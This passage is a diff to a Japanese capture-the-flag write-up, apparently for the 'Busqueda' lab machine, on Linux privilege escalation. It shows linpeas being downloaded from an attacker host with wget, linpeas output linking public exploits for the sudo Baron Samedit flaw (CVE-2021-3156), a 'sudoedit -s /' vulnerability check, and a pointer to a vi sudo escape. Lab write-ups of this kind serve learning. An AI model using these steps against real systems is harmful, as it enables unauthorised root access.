@@ -109,10 +109,34 @@ svc@busqueda:~$ wget 10.10.14.8:8000/linpeas.sh
 less -r /dev/shm/linpeas.txt #Read with colors
 ```
 
+[CVE-2021-3156: Sudoの脆弱性(Baron Samedit)は深刻。すぐにアップデートを!!! - Qiita](https://qiita.com/dokukobura/items/7b6ad6ecc1f191218bd7) これで権限昇格できる可能性がある。
 
+```
+[+] [CVE-2021-3156] sudo Baron Samedit
 
+   Details: https://www.qualys.com/2021/01/26/cve-2021-3156/baron-samedit-heap-based-overflow-sudo.txt
+   Exposure: less probable
+   Tags: mint=19,ubuntu=18|20, debian=10
+   Download URL: https://codeload.github.com/blasty/CVE-2021-3156/zip/main
 
+[+] [CVE-2021-3156] sudo Baron Samedit 2
 
+   Details: https://www.qualys.com/2021/01/26/cve-2021-3156/baron-samedit-heap-based-overflow-sudo.txt
+   Exposure: less probable
+   Tags: centos=6|7|8,ubuntu=14|16|17|18|19|20, debian=9|10
+   Download URL: https://codeload.github.com/worawit/CVE-2021-3156/zip/main
+```
+
+"sudoedit: "から始まるエラーが表示されたら、CVE-2021-3156の脆弱性があるシステムらしい。
+```
+svc@busqueda:~$ sudoedit -s /
+sudoedit -s /
+sudoedit: invalid option -- 's'
+usage: sudoedit -h | -V
+usage: sudoedit [-ABknS] [-r role] [-t type] [-C num] [-D directory] [-g group]
+                [-h host] [-p prompt] [-R directory] [-T timeout] [-u user]
+                file ...
+```
 
 ### viの権限昇格
 [viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
